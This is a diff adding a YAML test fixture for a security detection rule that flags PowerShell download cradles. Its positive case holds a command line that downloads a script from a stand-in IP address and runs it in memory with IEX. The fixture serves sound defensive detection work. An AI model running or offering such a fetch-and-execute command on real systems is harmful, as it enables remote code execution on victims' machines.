@@ -1,0 +1,32 @@
+rule: detections/rules/soc_endpoint_powershell_download_cradle.yaml
+table: DeviceProcessEvents
+positive_cases:
+  - name: Download cradle
+    rows:
+      - Timestamp: '2026-12-01T03:00:00Z'
+        DeviceId: 00000000-0000-0000-0000-0000000000d1
+        DeviceName: ws-au-01.example.local
+        AccountName: jcitizen
+        AccountSid: S-1-5-21-1-1-1-1105
+        InitiatingProcessAccountName: jcitizen
+        InitiatingProcessFileName: explorer.exe
+        InitiatingProcessCommandLine: explorer.exe
+        FolderPath: C:\Windows\System32\cmd.exe
+        ReportId: 4001
+        FileName: powershell.exe
+        ProcessCommandLine: powershell -nop -c "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.9/a')"
+negative_cases:
+  - name: Download saved to a file
+    rows:
+      - Timestamp: '2026-12-01T03:00:00Z'
+        DeviceId: 00000000-0000-0000-0000-0000000000d1
+        DeviceName: ws-au-01.example.local
+        AccountName: jcitizen
+        AccountSid: S-1-5-21-1-1-1-1105
+        InitiatingProcessAccountName: jcitizen
+        InitiatingProcessFileName: explorer.exe
+        InitiatingProcessCommandLine: explorer.exe
+        FolderPath: C:\Windows\System32\cmd.exe
+        ReportId: 4001
+        FileName: powershell.exe
+        ProcessCommandLine: powershell Invoke-WebRequest https://vendor.example/a.msi -OutFile a.msi
